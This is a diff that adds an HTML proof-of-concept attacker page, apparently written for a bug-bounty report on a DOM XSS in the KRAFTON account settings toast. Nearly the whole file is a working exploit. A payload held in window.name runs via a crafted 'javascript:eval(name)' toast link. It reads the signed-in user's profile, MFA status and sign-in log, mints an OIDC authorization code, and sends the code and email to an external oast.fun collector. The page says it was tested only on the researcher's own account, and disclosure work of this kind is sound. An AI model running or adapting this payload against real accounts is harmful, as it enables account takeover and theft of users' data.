@@ -1,0 +1,21 @@
+<!doctype html>
+<html><head>
+<meta name="robots" content="noindex, nofollow"><meta charset="utf-8"><title>KRAFTON account security check</title>
+<style>body{font:16px system-ui;margin:60px auto;max-width:620px}button{font-size:18px;padding:12px 22px}</style>
+</head><body>
+<h2>Attacker page - PoC for Buggy finding 11962 (accounts.krafton.com toast DOM XSS)</h2>
+<p>This page stores the attack script in <code>window.name</code> and sends the browser to the
+KRAFTON settings page with a crafted <code>messageArgs</code> toast. Clicking the toast link
+("Change Password") runs the script inside the <code>https://accounts.krafton.com</code> origin:
+it reads the signed-in account's profile, MFA state and sign-in log, mints an OIDC authorization
+code for the account and sends it to the attacker's collector.</p>
+<p>Demonstrated against the researcher's own test account only.</p>
+<button id="go">Go to KRAFTON account settings</button>
+<script>
+var PAYLOAD = "(async function(){var Q=String.fromCharCode(34),NL=String.fromCharCode(10);var p=document.createElement('pre');p.id='pwn';p.style.cssText='position:fixed;left:0;top:0;right:0;bottom:0;z-index:999999;margin:0;padding:14px;background:#000;color:#0f0;font:13px monospace;white-space:pre-wrap;word-break:break-all;overflow:auto';document.body.appendChild(p);var L=[];var log=function(t){L.push(t);p.textContent=L.join(NL)};log('XSS running in origin '+location.origin+'  document.domain='+document.domain);var g=async function(u){var r=await fetch(u,{credentials:'include'});return await r.text()};var pr=await g('/settings/profile');log('[GET /settings/profile] '+pr);var mf=await g('/settings/mfa');log('[GET /settings/mfa] '+mf);var lg=await g('/settings/logs/sign-in');log('[GET /settings/logs/sign-in] '+lg.slice(0,400));var em=JSON.parse(pr).profile.email;await fetch('/oidc/auth?client_id=97e70a24-2216-485c-8625-cc99f62254a7&redirect_uri=https%3A%2F%2Fcreators.krafton.com%2Fen-US%2Flogin-redirect&response_type=code&scope=openid%20mfa%20kcn%20gpp_gamelinks%20offline_access&state=poc11962&code_challenge=E9Melhoa2OwvFrEMTJguCHaoeK1t8URWbuGJSstw-cM&code_challenge_method=S256&response_mode=form_post',{credentials:'include'});var h=await g('/oidc/selector/confirm?loginBy=local&email='+encodeURIComponent(em));var s=h.split('name='+Q+'code'+Q+' value='+Q);var c=s[1]?s[1].split(Q)[0]:'NONE';log('[OIDC code minted in victim session] '+c);await fetch('https://le6l4i2c4k6eboaoqeat8e4ir83xnre9s.oast.fun/x?code='+c+'&e='+encodeURIComponent(em),{mode:'no-cors'});log('[code+email sent to attacker collector le6l4i2c4k6eboaoqeat8e4ir83xnre9s.oast.fun]')})()";
+document.getElementById('go').onclick = function(){
+  window.name = PAYLOAD;
+  location.href = 'https://accounts.krafton.com/v2/en/settings/connections-accounts?message=login.change-password-to-recover-account&messageType=error&messageArgs=WyJqYXZhc2NyaXB0OmV2YWwobmFtZSkiXQ%3D%3D';
+};
+</script>
+</body></html>
